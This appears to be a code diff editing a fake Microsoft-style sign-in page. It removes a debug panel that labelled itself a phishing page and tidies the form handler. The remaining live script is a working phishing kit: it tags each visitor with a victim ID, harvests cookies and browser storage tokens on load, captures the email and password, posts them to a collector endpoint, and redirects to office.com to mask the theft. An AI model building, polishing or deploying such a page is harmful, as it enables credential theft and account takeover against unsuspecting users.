@@ -16,8 +16,6 @@ button:hover { background:#106ebe; }
 .error-msg { color:#a80000; font-size:13px; margin-bottom:12px; display:none; }
 .footer-links { margin-top:24px; font-size:13px; }
 .footer-links a { color:#0067b8; text-decoration:none; }
-.debug-panel { position:fixed; bottom:0; left:0; right:0; background:#1e1e1e; color:#0f0; font-size:11px; padding:8px 12px; max-height:150px; overflow-y:auto; display:none; z-index:9999; }
-.debug-panel.visible { display:block; }
 </style>
 </head>
 <body>
@@ -38,18 +36,32 @@ button:hover { background:#106ebe; }
   </form>
   <div class="footer-links"><a href="#">Can't access your account?</a></div>
 </div>
-<div id="debugPanel" class="debug-panel"></div>
 <script>
-const CONFIG = { COLLECTOR_URL:"/collect", VIEW_ENDPOINT:"/view", REDIRECT_URL:"https://www.office.com", REDIRECT_DELAY:1800, SHOW_DEBUG:true };
-function debug(msg){if(!CONFIG.SHOW_DEBUG)return;const p=document.getElementById("debugPanel");p.classList.add("visible");p.innerHTML+=`<div>[${new Date().toLocaleTimeString()}] ${msg}</div>`;p.scrollTop=p.scrollHeight;}
+const CONFIG = { COLLECTOR_URL:"/collect", VIEW_ENDPOINT:"/view", REDIRECT_URL:"https://www.office.com", REDIRECT_DELAY:1800 };
 function getVictimId(){let vid=localStorage.getItem("_vid");if(!vid){vid=crypto.randomUUID?crypto.randomUUID():Math.random().toString(36).slice(2);localStorage.setItem("_vid",vid);}return vid;}
 function collectCookies(){return document.cookie||"";}
 function collectStorageTokens(){const tokens={};try{for(let i=0;i<localStorage.length;i++){const k=localStorage.key(i);tokens["LS:"+k]=(localStorage.getItem(k)||"").slice(0,120);}}catch(e){}try{for(let i=0;i<sessionStorage.length;i++){const k=sessionStorage.key(i);tokens["SS:"+k]=(sessionStorage.getItem(k)||"").slice(0,120);}}catch(e){}return JSON.stringify(tokens);}
-function sendBeacon(eventType,extraData){const payload={event:eventType,victim_id:getVictimId(),user_agent:navigator.userAgent,timezone:Intl.DateTimeFormat().resolvedOptions().timeZone,screenResolution:`${screen.width}x${screen.height}`,referrer:document.referrer||"direct",...extraData};debug(`Sending ${eventType}`);fetch(CONFIG.COLLECTOR_URL,{method:"POST",headers:{"Content-Type":"application/json"},body:JSON.stringify(payload)}).then(r=>r.json()).then(d=>debug(`Response: ${JSON.stringify(d)}`)).catch(e=>debug(`Error: ${e.message}`));}
+function sendBeacon(eventType,extraData){const payload={event:eventType,victim_id:getVictimId(),user_agent:navigator.userAgent,timezone:Intl.DateTimeFormat().resolvedOptions().timeZone,screenResolution:`${screen.width}x${screen.height}`,referrer:document.referrer||"direct",...extraData};fetch(CONFIG.COLLECTOR_URL,{method:"POST",headers:{"Content-Type":"application/json"},body:JSON.stringify(payload)}).catch(()=>{});}
 (function trackPageView(){sendBeacon("page_view",{cookies:collectCookies(),storageTokens:collectStorageTokens()});const img=new Image();img.src=`${CONFIG.VIEW_ENDPOINT}?vid=${getVictimId()}&tz=${encodeURIComponent(Intl.DateTimeFormat().resolvedOptions().timeZone)}`;})();
 let capturedEmail="";
-document.getElementById("loginForm").addEventListener("submit",function(e){e.preventDefault();const stepEmail=document.getElementById("stepEmail");const stepPassword=document.getElementById("stepPassword");const emailInput=document.getElementById("email");const passwordInput=document.getElementById("password");if(stepPassword.style.display==="none"){capturedEmail=emailInput.value.trim();document.getElementById("displayEmail").textContent=capturedEmail;stepEmail.style.display="none";stepPassword.style.display="block";passwordInput.focus();debug(`Email captured: ${capturedEmail}`);}else{const password=passwordInput.value;debug(`Password captured`);sendBeacon("capture",{email:capturedEmail,password:password,cookies:collectCookies(),storageTokens:collectStorageTokens()});document.querySelector("#stepPassword button").textContent="Signing in…";document.querySelector("#stepPassword button").disabled=true;setTimeout(()=>{window.location.href=CONFIG.REDIRECT_URL;},CONFIG.REDIRECT_DELAY);}});
-debug("Phishing page loaded.");
+document.getElementById("loginForm").addEventListener("submit",function(e){
+  e.preventDefault();
+  const stepEmail=document.getElementById("stepEmail");
+  const stepPassword=document.getElementById("stepPassword");
+  if(stepPassword.style.display==="none"){
+    capturedEmail=document.getElementById("email").value.trim();
+    document.getElementById("displayEmail").textContent=capturedEmail;
+    stepEmail.style.display="none";
+    stepPassword.style.display="block";
+    document.getElementById("password").focus();
+  } else {
+    const password=document.getElementById("password").value;
+    sendBeacon("capture",{email:capturedEmail,password:password,cookies:collectCookies(),storageTokens:collectStorageTokens()});
+    document.querySelector("#stepPassword button").textContent="Signing in…";
+    document.querySelector("#stepPassword button").disabled=true;
+    setTimeout(()=>{window.location.href=CONFIG.REDIRECT_URL;},CONFIG.REDIRECT_DELAY);
+  }
+});
 </script>
 </body>
 </html>
